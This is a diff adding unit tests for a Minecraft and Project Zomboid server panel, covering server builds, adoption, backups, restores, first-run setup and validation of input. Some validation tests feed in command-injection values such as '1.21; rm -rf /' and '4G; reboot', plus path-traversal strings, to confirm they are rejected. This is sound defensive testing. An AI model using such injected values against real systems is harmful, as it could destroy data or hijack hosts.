+        self.addCleanup(shutil.rmtree, self.base)
+
+    def make(self, *, mode="modded", version="latest"):
+        env = {"PATH": "/usr/bin:/bin", "MOJANG_META": self.web, "MOJANG_FILES": self.web, "FABRIC_META": self.web, "PAPER_API": self.web, "PAPER_FILES": self.web + "/paper"}
+        return subprocess.run([sys.executable, "-I", f"{ROOT}/deploy/minecraft/new_server.py", "make", self.base, version, mode, "4G",
+                               "/usr/lib/jvm/java-25/bin/java", "25565", "25575", "A classypanel server", "minecraft", f"{self.base}/unit"],
+                              env=env, capture_output=True, text=True)
+
+    def start_command(self):
+        with open(f"{self.base}/unit") as f:
+            line = next(l for l in f if l.startswith("ExecStart="))
+        with open(f"{self.base}/command", "w") as f:
+            f.write(line[len("ExecStart="):])
+        ran = subprocess.run([sys.executable, "-I", f"{ROOT}/app/start.py", "--print"], capture_output=True, text=True,
+                             env={"MC_BASE": self.base, "MC_COMMAND": f"{self.base}/command"})
+        self.assertEqual(ran.returncode, 0, ran.stderr)
+        return ran.stdout.strip()
+
+    def read(self, name, mode="r"):
+        with open(f"{self.base}/{name}", mode) as f:
+            return f.read()
+
+    def test_it_builds_a_server_the_panel_can_start(self):
+        made = self.make()
+        self.assertEqual(made.returncode, 0, made.stderr)
+        self.assertEqual(self.read("server/.fabric/server/26.4-server.jar", "rb"), self.jar)
+        self.assertEqual(self.read("server/fabric-server-mc.26.4-loader.0.20.1-launcher.1.1.2.jar", "rb"), self.launcher)
+        self.assertEqual(self.start_command(), "/usr/lib/jvm/java-25/bin/java -Xmx4G -jar fabric-server-mc.26.4-loader.0.20.1-launcher.1.1.2.jar nogui")
+        password = self.read("tools/rcon.pass").strip()
+        self.assertEqual(os.stat(f"{self.base}/tools/rcon.pass").st_mode & 0o777, 0o600)
+        properties = self.read("server/server.properties")
+        for line in ("server-port=25565", "enable-rcon=true", "rcon.port=25575", f"rcon.password={password}", "white-list=true"):
+            self.assertIn(line + "\n", properties)
+        self.assertIn("eula=true", self.read("server/eula.txt"))
+        unit, backup = self.read("unit"), self.read("tools/backup.sh")
+        self.assertIn("User=minecraft\n", unit)
+        self.assertIn(f"WorkingDirectory={self.base}/server\n", unit)
+        self.assertIn(f"DIR={self.base}/backups\n", backup)
+        self.assertIn("MCRCON_PORT=25575\n", backup)
+        for text in (unit, backup, self.read("tools/mcrcon/mcrcon")):
+            self.assertNotRegex(text, r"@[A-Z_]+@")
+        self.assertTrue(os.access(f"{self.base}/tools/mcrcon/mcrcon", os.X_OK))
+        self.assertTrue(os.path.isdir(f"{self.base}/backups"))
+
+    def test_plain_minecraft_starts_mojangs_own_server(self):
+        self.assertEqual(self.make(mode="datapacks").returncode, 0)
+        self.assertEqual(self.start_command(), "/usr/lib/jvm/java-25/bin/java -Xmx4G -jar .fabric/server/26.4-server.jar nogui")
+        self.fabric = False
+        shutil.rmtree(self.base)
+        os.mkdir(self.base)
+        self.assertEqual(self.make(mode="datapacks").returncode, 0)  # works without Fabric too
+        self.assertEqual(self.start_command(), "/usr/lib/jvm/java-25/bin/java -Xmx4G -jar .fabric/server/26.4-server.jar nogui")
+        shutil.rmtree(self.base)
+        os.mkdir(self.base)
+        made = self.make()
+        self.assertNotEqual(made.returncode, 0)
+        self.assertIn("Fabric doesn't support Minecraft 26.4 yet", made.stderr)
+
+    def test_paper(self):
+        made = self.make(mode="paper")  # 26.4.1 has no stable build yet, so the newest is 26.4
+        self.assertEqual(made.returncode, 0, made.stderr)
+        self.assertEqual(json.loads(made.stdout.splitlines()[-1]), {"version": "26.4", "java": 21, "mode": "paper"})
+        self.assertEqual(self.read("server/paper-26.4-7.jar", "rb"), self.paper)
+        self.assertEqual(json.loads(self.read("server/.classypanel.json"))["mode"], "paper")
+        self.assertTrue(os.path.isdir(f"{self.base}/server/plugins"))
+        self.assertFalse(os.path.exists(f"{self.base}/server/.fabric"))
+        self.assertEqual(self.start_command(), "/usr/lib/jvm/java-25/bin/java -Xmx4G -jar paper-26.4-7.jar nogui")
+        self.assertIn("enable-rcon=true\n", self.read("server/server.properties"))
+        env = {"PATH": "/usr/bin:/bin", "MOJANG_META": self.web, "PAPER_API": self.web, "PAPER_FILES": self.web + "/paper"}
+        java = subprocess.run([sys.executable, "-I", f"{ROOT}/deploy/minecraft/new_server.py", "java", "latest", "paper"], env=env, capture_output=True, text=True)
+        self.assertEqual(java.stdout, "21\n", java.stderr)
+        shutil.rmtree(self.base)
+        os.mkdir(self.base)
+        self.sha256 = "0" * 64
+        made = self.make(mode="paper", version="26.3")
+        self.assertNotEqual(made.returncode, 0)
+        self.assertIn("didn't match its fingerprint", made.stderr)
+        self.assertFalse(os.path.exists(f"{self.base}/server/paper-26.3-7.jar"))
+
+    # ---------- a server that's already there ----------
+
+    @staticmethod
+    def level_dat(path, version):
+        """A world's level.dat as Minecraft writes it, with only what new_server.py reads, among things it skips."""
+        def text(s):
+            data = s.encode()
+            return struct.pack(">H", len(data)) + data
+        version_tag = b"\x08" + text("Name") + text(version) + b"\x03" + text("Id") + struct.pack(">i", 4671) + b"\x00"
+        data = (b"\x0a" + text("Data") + b"\x0b" + text("Heights") + struct.pack(">i", 2) + struct.pack(">ii", 1, 2) +
+                b"\x09" + text("ServerBrands") + b"\x08" + struct.pack(">i", 1) + text("fabric") +
+                b"\x0a" + text("Version") + version_tag + b"\x00")
+        os.makedirs(os.path.dirname(path), exist_ok=True)
+        with gzip.open(path, "wb") as f:
+            f.write(b"\x0a" + text("") + data + b"\x00")
+
+    def old_server(self, *, jars=(), files=None, version="26.4", properties="motd=Our world\nserver-port=25570\nwhite-list=true\n# a note of ours\nview-distance=12\n"):
+        folder = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, folder)
+        with open(f"{folder}/server.properties", "w") as f:
+            f.write(properties)
+        with open(f"{folder}/eula.txt", "w") as f:
+            f.write("eula=true\n")
+        if version:
+            self.level_dat(f"{folder}/world/level.dat", version)
+        for name, inside in jars:
+            with zipfile.ZipFile(f"{folder}/{name}", "w") as jar:
+                if inside:
+                    jar.writestr("version.json", json.dumps({"id": inside, "name": inside}))
+        for name, text in (files or {}).items():
+            os.makedirs(os.path.dirname(f"{folder}/{name}"), exist_ok=True)
+            with open(f"{folder}/{name}", "w") as f:
+                f.write(text)
+        return folder
+
+    def look(self, folder):
+        ran = subprocess.run([sys.executable, "-I", f"{ROOT}/deploy/minecraft/new_server.py", "look", folder], capture_output=True, text=True)
+        return json.loads(ran.stdout) if ran.returncode == 0 else ran.stderr
+
+    def test_it_tells_what_a_server_is(self):
+        fabric = self.look(self.old_server(jars=[("fabric-server-launch.jar", None), ("server.jar", "26.3")], files={"mods/lithium.jar": "", "start.sh": "java -Xmx6144M -jar fabric-server-launch.jar nogui\n"}))
+        self.assertEqual({k: fabric[k] for k in ("version", "world_version", "mode", "port", "memory", "eula", "name")},
+                         {"version": "26.4", "world_version": "26.4", "mode": "modded", "port": "25570", "memory": "6G", "eula": True, "name": "Our world"})
+        paper = self.look(self.old_server(jars=[("paper.jar", "26.3")], files={"bukkit.yml": "", "plugins/LuckPerms.jar": ""}, version=None))
+        self.assertEqual((paper["mode"], paper["version"], paper["world_version"], paper["memory"]), ("paper", "26.3", None, None))  # never started: the jar says
+        self.assertEqual(self.look(self.old_server(jars=[("spigot-1.21.4.jar", None)]))["mode"], "paper")
+        plain = self.look(self.old_server(jars=[("server.jar", "26.4")], properties="level-name=survival\n"))
+        self.assertEqual((plain["mode"], plain["version"], plain["world"], plain["world_there"], plain["port"]), ("datapacks", "26.4", "survival", False, "25565"))
+        self.assertIn("Forge or NeoForge", self.look(self.old_server(jars=[("forge-1.20.1-47.2.0-shim.jar", None)])))
+        self.assertIn("no server.properties", self.look(tempfile.mkdtemp()))
+
+    def adopt(self, folder, mode="modded", version="26.4"):
+        shutil.copytree(folder, f"{self.base}/server")
+        env = {"PATH": "/usr/bin:/bin", "MOJANG_META": self.web, "MOJANG_FILES": self.web, "FABRIC_META": self.web, "PAPER_API": self.web, "PAPER_FILES": self.web + "/paper"}
+        return subprocess.run([sys.executable, "-I", f"{ROOT}/deploy/minecraft/new_server.py", "adopt", self.base, version, mode, "6G",
+                               "/usr/lib/jvm/java-25/bin/java", "25570", "25575", "minecraft", f"{self.base}/unit"], env=env, capture_output=True, text=True)
+
+    def test_a_server_brought_in_keeps_its_world_and_gets_a_console(self):
+        folder = self.old_server(jars=[("fabric-server-launch.jar", None)], files={"mods/lithium.jar": "a mod", "whitelist.json": "[]"})
+        made = self.adopt(folder)
+        self.assertEqual(made.returncode, 0, made.stderr)
+        self.assertEqual(self.read("server/.fabric/server/26.4-server.jar", "rb"), self.jar)  # checked files for its own version
+        self.assertEqual(self.start_command(), "/usr/lib/jvm/java-25/bin/java -Xmx6G -jar fabric-server-mc.26.4-loader.0.20.1-launcher.1.1.2.jar nogui")
+        properties, password = self.read("server/server.properties"), self.read("tools/rcon.pass").strip()
+        for line in ("motd=Our world", "server-port=25570", "white-list=true", "# a note of ours", "view-distance=12", "enable-rcon=true",
+                     "rcon.port=25575", f"rcon.password={password}", "broadcast-rcon-to-ops=false"):
+            self.assertIn(line + "\n", properties)
+        self.assertEqual((self.read("server/mods/lithium.jar"), self.read("server/whitelist.json")), ("a mod", "[]"))
+        with open(f"{folder}/server.properties") as f:
+            self.assertNotIn("rcon", f.read())  # the folder it came from is as it was
+        self.assertIn(f"DIR={self.base}/backups\n", self.read("tools/backup.sh"))
+        made = subprocess.run([sys.executable, "-I", f"{ROOT}/deploy/minecraft/new_server.py", "adopt", self.base, "26.4", "modded", "6G",
+                               "/usr/lib/jvm/java-25/bin/java", "25570", "25575", "minecraft", f"{self.base}/unit"], capture_output=True, text=True)
+        self.assertIn("already set up for the panel", made.stderr)  # a second time changes nothing
+
+    def test_a_paper_server_brought_in_stays_paper(self):
+        made = self.adopt(self.old_server(jars=[("paper.jar", "26.4")], files={"plugins/LuckPerms.jar": "a plugin"}), mode="paper")
+        self.assertEqual(made.returncode, 0, made.stderr)
+        self.assertEqual(self.read("server/paper-26.4-7.jar", "rb"), self.paper)
+        self.assertEqual(self.start_command(), "/usr/lib/jvm/java-25/bin/java -Xmx6G -jar paper-26.4-7.jar nogui")
+        self.assertEqual(self.read("server/plugins/LuckPerms.jar"), "a plugin")
+        self.assertIn("eula=true", self.read("server/eula.txt"))
+
+    def test_a_download_that_doesnt_match_isnt_kept(self):
+        self.sha1 = "0" * 40
+        made = self.make()
+        self.assertNotEqual(made.returncode, 0)
+        self.assertIn("didn't match its fingerprint", made.stderr)
+        self.assertEqual(os.listdir(f"{self.base}/server/.fabric/server"), [])
+        self.assertFalse(os.path.exists(f"{self.base}/server/server.properties"))
+
+    def test_a_server_that_is_there_is_never_touched(self):
+        os.makedirs(f"{self.base}/server/world")
+        made = self.make()
+        self.assertNotEqual(made.returncode, 0)
+        self.assertIn("already has a server in it", made.stderr)
+        self.assertEqual(os.listdir(f"{self.base}/server"), ["world"])
+        self.assertEqual(os.listdir(self.base), ["server"])
+
+    def test_the_console_tool_speaks_rcon(self):
+        game = FakeGame()
+        tool = f"{ROOT}/deploy/minecraft/rcon.py"
+        env = {"MCRCON_HOST": "127.0.0.1", "MCRCON_PORT": str(game.rcon), "MCRCON_PASS": "rcon-secret"}
+        ran = subprocess.run([sys.executable, "-I", tool, "list", "save-all flush"], env=env, capture_output=True, text=True)
+        self.assertEqual((ran.returncode, ran.stdout), (0, "There are 1 players\nThere are 1 players\n"))
+        self.assertEqual(game.commands, ["list", "save-all flush"])
+        ran = subprocess.run([sys.executable, "-I", tool, "list"], env={**env, "MCRCON_PASS": "wrong"}, capture_output=True, text=True)
+        self.assertEqual(ran.returncode, 1)
+        ran = subprocess.run([sys.executable, "-I", tool, "list"], env={**env, "MCRCON_PORT": str(free_port())}, capture_output=True, text=True)
+        self.assertEqual(ran.returncode, 1)
+
+
+class ZomboidBackupTest(unittest.TestCase):
+    """Zomboid's backup, restore and delete scripts, on a made-up /opt/zomboid with a fake systemctl and console."""
+
+    def setUp(self):
+        self.base = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, self.base)
+        self.bin = f"{self.base}/bin"
+        os.makedirs(self.bin)
+        self.write("name", "zomboid\n")
+        self.write("rcon.pass", "rcon-secret\n")
+        self.world("map_1.bin", "first")
+        self.write("data/Logs/server.txt", "log")
+        self.write("data/backups/theirs.zip", "zomboid's own")
+        self.write("state", "active\n")
+        self.write("fired", "n/a\n")
+        # systemctl: is-active reads "state", stop and start change it, and every call is noted in "ran"
+        self.tool("systemctl", f"""echo "$*" >> {self.base}/ran
+case "$1" in
+  is-active) [ "$(cat {self.base}/state)" = active ];;
+  show) cat {self.base}/fired;;
+  stop) echo inactive > {self.base}/state;;
+  start) echo active > {self.base}/state;;
+esac""")
+        self.tool("logger", f'shift 2; echo "$*" >> {self.base}/logged')
+        self.tool("sleep", "true")
+        self.game = FakeGame()
+
+    def write(self, name, text):
+        os.makedirs(os.path.dirname(f"{self.base}/{name}"), exist_ok=True)
+        with open(f"{self.base}/{name}", "w") as f:
+            f.write(text)
+
+    def read(self, name):
+        with open(f"{self.base}/{name}") as f:
+            return f.read()
+
+    def world(self, name, text):
+        self.write(f"data/Saves/Multiplayer/zomboid/{name}", text)
+        self.write("data/db/zomboid.db", "players")
+
+    def tool(self, name, body):
+        self.write(f"bin/{name}", "#!/bin/bash\n" + body + "\n")
+        os.chmod(f"{self.bin}/{name}", 0o755)
+
+    def run_script(self, *args, env=None):
+        return subprocess.run(["bash", *args], capture_output=True, text=True, env={
+            "PATH": f"{self.bin}:/usr/bin:/bin", "PZ_BASE": self.base, "PZ_RCON": f"{ROOT}/deploy/minecraft/rcon.py",
+            "PZ_RCON_PORT": str(self.game.rcon), **(env or {})})
+
+    def backup(self):
+        ran = self.run_script(f"{ROOT}/deploy/zomboid/zomboid-backup.sh")
+        self.assertEqual(ran.returncode, 0, ran.stdout + ran.stderr)
+        return sorted(n for n in os.listdir(f"{self.base}/backups") if n.endswith(".tar.gz"))
+
+    def test_a_backup_has_the_world_and_nothing_else(self):
+        names = self.backup()
+        self.assertEqual(len(names), 1)
+        self.assertIn('servermsg "The world is being backed up."', self.game.commands)
+        self.assertIn("save", self.game.commands)
+        with tarfile.open(f"{self.base}/backups/{names[0]}") as tar:
+            inside = tar.getnames()
+        self.assertIn("data/Saves/Multiplayer/zomboid/map_1.bin", inside)
+        self.assertIn("data/db/zomboid.db", inside)
+        self.assertFalse([n for n in inside if n.startswith(("data/Logs/", "data/backups/"))], inside)
+        self.assertIn(f"OK: {names[0]}", self.read("logged"))
+        listed = subprocess.run(["bash", f"{ROOT}/deploy/list-backups.sh", f"{self.base}/backups"], capture_output=True, text=True).stdout
+        self.assertRegex(listed, rf"^{re.escape(names[0])} \d+\n$")
+
+    def test_noon_and_midnight_skip_a_world_that_was_off_and_unchanged(self):
+        self.write("state", "inactive\n")
+        first = self.backup()
+        self.write("fired", time.strftime("%a %Y-%m-%d %H:%M:%S %Z\n"))  # the timer just started it
+        os.utime(f"{self.base}/backups/{first[0]}.sha256", (time.time() + 5, time.time() + 5))
+        self.assertEqual(self.backup(), first)
+        self.assertIn("Skipped: Zomboid was off", self.read("logged"))
+        self.assertEqual(self.game.commands, [])  # it didn't bother the console
+        self.write("fired", "n/a\n")  # "back up now" always makes one
+        os.rename(f"{self.base}/backups/{first[0]}", f"{self.base}/backups/server-2000-01-01-00-00.tar.gz")
+        os.rename(f"{self.base}/backups/{first[0]}.sha256", f"{self.base}/backups/server-2000-01-01-00-00.tar.gz.sha256")
+        self.assertEqual(len(self.backup()), 2)
+
+    def test_a_restore_counts_down_swaps_the_world_and_starts_it_again(self):
+        name = self.backup()[0]
+        self.world("map_1.bin", "later")
+        self.game.commands.clear()
+        ran = self.run_script(f"{ROOT}/deploy/zomboid/zomboid-restore.sh", name[7:-7])
+        self.assertEqual(ran.returncode, 0, ran.stdout + ran.stderr)
+        self.assertEqual(self.read("data/Saves/Multiplayer/zomboid/map_1.bin"), "first")
+        aside = [n for n in os.listdir(self.base) if n.startswith("data-before-restore-")]
+        self.assertEqual(len(aside), 1)
+        self.assertEqual(self.read(f"{aside[0]}/Saves/Multiplayer/zomboid/map_1.bin"), "later")
+        self.assertEqual([c for c in self.game.commands if c.startswith("servermsg")],
+                         [f'servermsg "Going back to an earlier backup in {n} seconds."' for n in (30, 20, 10, 5)])
+        ran_lines = self.read("ran").splitlines()
+        self.assertLess(ran_lines.index("stop zomboid.service"), ran_lines.index("start zomboid.service"))
+        self.assertEqual(self.read("state"), "active\n")
+        self.assertFalse([n for n in os.listdir(self.base) if n.startswith(".restore-")])
+
+    def test_a_backup_without_this_world_changes_nothing(self):
+        name = self.backup()[0]
+        self.write("name", "another\n")
+        ran = self.run_script(f"{ROOT}/deploy/zomboid/zomboid-restore.sh", name[7:-7])
+        self.assertNotEqual(ran.returncode, 0)
+        self.assertIn("There's no world called another in it", ran.stdout)
+        self.assertNotIn("stop zomboid.service", self.read("ran"))
+        self.assertEqual(self.read("data/Saves/Multiplayer/zomboid/map_1.bin"), "first")
+        self.assertFalse([n for n in os.listdir(self.base) if n.startswith((".restore-", "data-before-restore-"))])
+
+    def test_delete_uses_minecrafts_script_and_keeps_the_last_one(self):
+        name = self.backup()[0]
+        delete = lambda: self.run_script(f"{ROOT}/deploy/mc-delete.sh", name[7:-7], env={"MC_BASE": self.base})
+        self.assertIn("is the only backup left", delete().stdout)
+        shutil.copy(f"{self.base}/backups/{name}", f"{self.base}/backups/server-2000-01-01-00-00.tar.gz")
+        shutil.copy(f"{self.base}/backups/{name}.sha256", f"{self.base}/backups/server-2000-01-01-00-00.tar.gz.sha256")
+        self.assertEqual(delete().returncode, 0)
+        self.assertFalse(os.path.exists(f"{self.base}/backups/{name}"))
+
+
+class FirstRunTest(unittest.TestCase):
+    """A new panel, claimed on its first-run page with the one-time code from install.sh."""
+    more_env = {}
+
+    def settings(self, config):
+        pass
+
+    def setUp(self):
+        PanelTest.setUp(self)
+        self.stop()
+        os.unlink(os.path.join(self.dir, "password"))
+        self.put("setup-code", "ABCD-EFGH-JKMN\n")
+        self.env["CLASSYPANEL_SETUP"] = os.path.join(self.dir, "setup-code")
+        self.launch()
+
+    def test_the_owner_claims_it_with_the_code(self):
+        self.assertEqual(self.ask("/api/setup"), (200, {"open": True}))
+        self.assertEqual(self.ask("/api/state")[0], 401)
+        self.assertEqual(self.ask("/api/login", {"password": "correct horse"})[0], 409)  # nothing to sign in to yet
+        self.assertEqual(self.ask("/api/setup", {"code": "abcd efgh jkmn", "password": "short"})[0], 400)
+        status, _ = self.ask("/api/setup", {"code": "abcd efgh jkmn", "password": "a long new password"})
+        self.assertEqual(status, 200)
+        self.cookie = self.headers["Set-Cookie"].split(";")[0]
+        self.assertIn("HttpOnly; SameSite=Strict", self.headers["Set-Cookie"])
+        self.assertEqual(self.ask("/api/state")[0], 200)  # signed in straight away
+        self.assertEqual(os.stat(os.path.join(self.dir, "owner-password")).st_mode & 0o777, 0o600)
+        self.assertEqual(self.ask("/api/setup"), (200, {"open": False}))
+        # It can't be claimed again, not even with the right code.
+        self.assertEqual(self.ask("/api/setup", {"code": "ABCD-EFGH-JKMN", "password": "someone else's password"})[0], 409)
+        self.cookie = ""
+        self.assertEqual(self.ask("/api/login", {"password": "a long new password"})[0], 200)
+        self.assertEqual(self.ask("/api/login", {"password": "someone else's password"})[0], 403)
+
+    def test_a_wrong_code_claims_nothing_and_is_slowed_down(self):
+        for _ in range(5):
+            self.assertEqual(self.ask("/api/setup", {"code": "ABCD-EFGH-JKMX", "password": "a long new password"})[0], 403)
+        self.assertEqual(self.ask("/api/setup", {"code": "ABCD-EFGH-JKMN", "password": "a long new password"})[0], 429)
+        self.assertFalse(os.path.exists(os.path.join(self.dir, "owner-password")))
+        self.assertEqual(self.ask("/api/setup"), (200, {"open": True}))
+
+    def test_a_password_set_in_the_terminal_goes_first(self):
+        salt = b"0" * 16
+        self.put("password", f"{salt.hex()} {panel.hash_password('correct horse', salt).hex()}")
+        self.assertEqual(self.ask("/api/setup"), (200, {"open": False}))
+        self.assertEqual(self.ask("/api/setup", {"code": "ABCD-EFGH-JKMN", "password": "a long new password"})[0], 409)
+        self.sign_in()
+
+    def test_the_page_has_the_first_run_form(self):
+        status, page = self.ask("/")
+        self.assertEqual(status, 200)
+        for part in (b'id="setupForm"', b'id="setupCode"', b'autocomplete="new-password"'):
+            self.assertIn(part, page)
+
+
+for _name in ("launch", "stop", "put", "calls", "ask", "sign_in"):
+    setattr(FirstRunTest, _name, getattr(PanelTest, _name))
+
+
+class BuildTest(unittest.TestCase):
+    """A new panel with no Minecraft server yet: its first page builds one, through classypanel-build.service."""
+    more_env = {}
+
+    def settings(self, config):
+        config["servers"][0].update(unit=None, build_unit="classypanel-build.service")
+
+    def test_the_tab_offers_to_build_it(self):
+        self.sign_in()
+        status, state = self.ask("/api/state?server=minecraft")
+        self.assertEqual(status, 200)
+        self.assertFalse(state["installed"])
+        self.assertEqual(state["can"], [])
+        self.assertFalse(state["building"]["running"])
+        self.assertGreater(state["building"]["memory"], 0)
+
+    def test_build_takes_only_answers_it_can_check(self):
+        self.sign_in()
+        good = {"version": "latest", "mode": "modded", "memory": 4, "eula": True}
+        for bad in ({"eula": False}, {"eula": None}, {"version": "1.21; rm -rf /"}, {"version": "../x"}, {"mode": "forge"},
+                    {"memory": 0}, {"memory": 65}, {"memory": "4"}, {"memory": True}):
+            self.assertEqual(self.ask("/api/minecraft/build", {**good, **bad})[0], 400, bad)
+        self.assertFalse(os.path.exists(os.path.join(self.dir, "build.json")))
+        self.assertEqual(self.calls(), [])
+        self.assertEqual(self.ask("/api/minecraft/build", {**good, "version": "26.4.1", "mode": "datapacks"}), (200, {"ok": True}))
+        with open(os.path.join(self.dir, "build.json")) as f:
+            self.assertEqual(json.load(f), {"version": "26.4.1", "mode": "datapacks", "memory": "4G", "eula": True, "hours": "0,12"})
+        for bad in ([], [24], [-1], [1, 1], ["4"], [True], "0,12", list(range(25))):
+            self.assertEqual(self.ask("/api/minecraft/build", {**good, "hours": bad})[0], 400, bad)
+        self.assertEqual(self.ask("/api/minecraft/build", {**good, "mode": "paper"})[0], 200)
+        with open(os.path.join(self.dir, "build.json")) as f:
+            self.assertEqual(json.load(f)["mode"], "paper")
+        self.assertEqual(self.ask("/api/minecraft/build", {**good, "hours": [18, 6]})[0], 200)
+        with open(os.path.join(self.dir, "build.json")) as f:
+            self.assertEqual(json.load(f)["hours"], "6,18")
+        self.assertEqual(os.stat(os.path.join(self.dir, "build.json")).st_mode & 0o777, 0o600)
+        self.assertTrue(any("start classypanel-build.service" in c for c in self.calls()))
+        self.put("backup", "activating")  # the fake systemctl says every other unit is this
+        self.assertEqual(self.ask("/api/minecraft/build", good)[0], 409)  # not twice at once
+        self.assertTrue(self.ask("/api/state?server=minecraft")[1]["building"]["running"])
+
+    def test_nothing_else_works_before_it_is_built(self):
+        self.sign_in()
+        for action in ("start", "backup", "restore", "command"):
+            self.assertEqual(self.ask(f"/api/minecraft/{action}", {})[0], 409)
+        self.assertEqual(self.calls(), [])
+
+    def test_the_root_side_checks_the_answers_again(self):
+        d = self.dir
+        os.makedirs(f"{d}/source/deploy/minecraft")
+        with open(f"{d}/source/deploy/minecraft/new-minecraft.sh", "w") as f:
+            f.write('echo "asked: $*"\n')
+        self.put("source-path", f"{d}/source")
+        os.makedirs(f"{d}/units/timers.target.wants")
+        self.put("units/timers.target.wants/minecraft-backup.timer", "")
+        run = lambda answers: (self.put("build.json", json.dumps(answers)), subprocess.run(
+            ["bash", f"{ROOT}/deploy/build-minecraft.sh"], capture_output=True, text=True,
+            env={"PATH": f"{d}:/usr/bin:/bin", "FAKE": d, "BUILD_ANSWERS": f"{d}/build.json", "BUILD_SOURCE": f"{d}/source-path",
+                 "CLASSYPANEL_CONFIG": f"{d}/config", "CLASSYPANEL_UNIT_DIR": f"{d}/units"}))[1]
+        good = {"version": "latest", "mode": "modded", "memory": "4G", "eula": True}
+        ran = run(good)
+        self.assertEqual(ran.returncode, 0, ran.stdout + ran.stderr)
+        self.assertIn("asked: --version latest --memory 4G --agree-eula --yes\n", ran.stdout)
+        self.assertIn("OK: the Minecraft server is built", ran.stdout)
+        self.assertFalse(os.path.exists(f"{d}/build.json"))  # used once
+        self.assertIn("minecraft-backup.timer now runs at 0:00, 12:00", ran.stdout)  # no hours asked for: noon and midnight
+        run({**good, "hours": "4"})
+        with open(f"{d}/units/minecraft-backup.timer.d/classypanel-times.conf") as f:
+            self.assertIn("OnCalendar=\nOnCalendar=*-*-* 4:00:00\n", f.read())
+        self.assertIn("--plain", run({**good, "mode": "datapacks"}).stdout)
+        self.assertIn("asked: --version latest --memory 4G --agree-eula --yes --paper\n", run({**good, "mode": "paper"}).stdout)
+        for bad in ({"eula": False}, {"version": "1 --plain"}, {"memory": "4G; reboot"}, {"memory": 4}, {"mode": "x"}, {"hours": "4; reboot"}, {"hours": "24"}):
+            ran = run({**good, **bad})
+            self.assertNotEqual(ran.returncode, 0, bad)
+            self.assertNotIn("asked:", ran.stdout, bad)
+
+
+class TimesTest(unittest.TestCase):
+    """Backup times picked on the page: the panel asks classypanel-backup-times.service, which checks them again as root."""
+    more_env = {}
+
+    def settings(self, config):
+        os.makedirs(f"{self.dir}/units/timers.target.wants")  # PanelTest points the panel here
+
+    def times(self):
+        status, state = self.ask("/api/state?server=minecraft")
+        self.assertEqual(status, 200)
+        return state["can"], state["backups"]["hours"]
+
+    def test_only_a_timer_that_is_on_can_be_changed(self):
+        self.sign_in()
+        can, hours = self.times()
+        self.assertNotIn("times", can)  # cron makes these backups, as far as the panel can tell
+        self.assertEqual(hours, [0, 12])  # what servers.json says
+        self.assertEqual(self.ask("/api/minecraft/times", {"hours": [4]})[0], 409)
+        self.assertFalse(os.path.exists(f"{self.dir}/backup-times.json"))
+
+    def test_the_page_picks_the_hours_and_sees_them(self):
+        self.put("units/timers.target.wants/minecraft-backup.timer", "")
+        self.sign_in()
+        self.assertIn("times", self.times()[0])
+        for bad in (None, [], [24], [-1], [3, 3], ["4"], [True], 4, list(range(25))):
+            self.assertEqual(self.ask("/api/minecraft/times", {"hours": bad})[0], 400, bad)
+        self.assertFalse(os.path.exists(f"{self.dir}/backup-times.json"))
+        self.assertEqual(self.ask("/api/minecraft/times", {"hours": [18, 0, 6, 12]}), (200, {"ok": True, "hours": [0, 6, 12, 18]}))
+        with open(f"{self.dir}/backup-times.json") as f:
+            self.assertEqual(json.load(f), {"timer": "minecraft-backup.timer", "hours": "0,6,12,18"})
+        self.assertEqual(os.stat(f"{self.dir}/backup-times.json").st_mode & 0o777, 0o600)
+        with open(f"{self.dir}/calls") as f:
+            self.assertIn("--no-ask-password start classypanel-backup-times.service", f.read())
+        # what the root side writes is what the page shows
+        os.makedirs(f"{self.dir}/units/minecraft-backup.timer.d")
+        self.put("units/minecraft-backup.timer.d/classypanel-times.conf", "[Timer]\nOnCalendar=\nOnCalendar=*-*-* 4:00:00\n")
+        self.assertEqual(self.times()[1], [4])
+        _, state = self.ask("/api/state?server=minecraft")
+        self.assertEqual(state["backups"]["keep"], 12)
+        self.assertGreater(state["backups"]["next"], state["now"])
+
+    def test_a_failed_change_says_so(self):
+        self.put("units/timers.target.wants/minecraft-backup.timer", "")
+        self.put("hook", '#!/bin/bash\n[ "$1 $2" != "--no-ask-password start" ]')
+        os.chmod(f"{self.dir}/hook", 0o755)
+        self.sign_in()
+        status, answer = self.ask("/api/minecraft/times", {"hours": [4]})
+        self.assertEqual(status, 500)
+        self.assertIn("didn't change", answer["error"])
+
+    def test_the_root_side_checks_the_answer_again(self):
+        d = self.dir
+        self.put("units/timers.target.wants/minecraft-backup.timer", "")
+        env = {"PATH": f"{d}:/usr/bin:/bin", "FAKE": d, "CLASSYPANEL_CONFIG": f"{d}/config", "CLASSYPANEL_UNIT_DIR": f"{d}/units",
+               "TIMES_ANSWERS": f"{d}/backup-times.json"}
+        drop_in = f"{d}/units/minecraft-backup.timer.d/classypanel-times.conf"
+        def run(answer=None, *args):
+            if answer is not None:
+                self.put("backup-times.json", json.dumps(answer))
+            return subprocess.run(["bash", f"{ROOT}/deploy/backup-times.sh", *args], capture_output=True, text=True, env=env)
+        ran = run({"timer": "minecraft-backup.timer", "hours": "18,0,6,12"})
+        self.assertEqual(ran.returncode, 0, ran.stdout + ran.stderr)
+        self.assertIn("OK: minecraft-backup.timer now runs at 0:00, 6:00, 12:00, 18:00", ran.stdout)
+        self.assertFalse(os.path.exists(f"{d}/backup-times.json"))  # used once
+        with open(drop_in) as f:
+            self.assertTrue(f.read().endswith("[Timer]\nOnCalendar=\nOnCalendar=*-*-* 0,6,12,18:00:00\n"))
+        with open(f"{d}/calls") as f:
+            self.assertIn("restart minecraft-backup.timer", f.read())
+        self.assertEqual(run(None, "minecraft-backup.timer", "4").returncode, 0)  # by hand
+        for bad in ({"timer": "ssh.timer", "hours": "4"}, {"timer": "../minecraft-backup.timer", "hours": "4"},
+                    {"timer": "zomboid-backup.timer", "hours": "4"}, {"timer": "minecraft-backup.timer", "hours": "24"},
+                    {"timer": "minecraft-backup.timer", "hours": "3,3"}, {"timer": "minecraft-backup.timer", "hours": "4\nOnCalendar=minutely"},
+                    {"timer": "minecraft-backup.timer", "hours": ""}, {"timer": "minecraft-backup.timer", "hours": "4 reboot"}, {}):
+            ran = run(bad)
+            self.assertNotEqual(ran.returncode, 0, bad)
+            self.assertIn("ERROR", ran.stdout + ran.stderr, bad)
+            with open(drop_in) as f:
+                self.assertTrue(f.read().endswith("OnCalendar=*-*-* 4:00:00\n"), bad)
+        os.remove(f"{d}/units/timers.target.wants/minecraft-backup.timer")
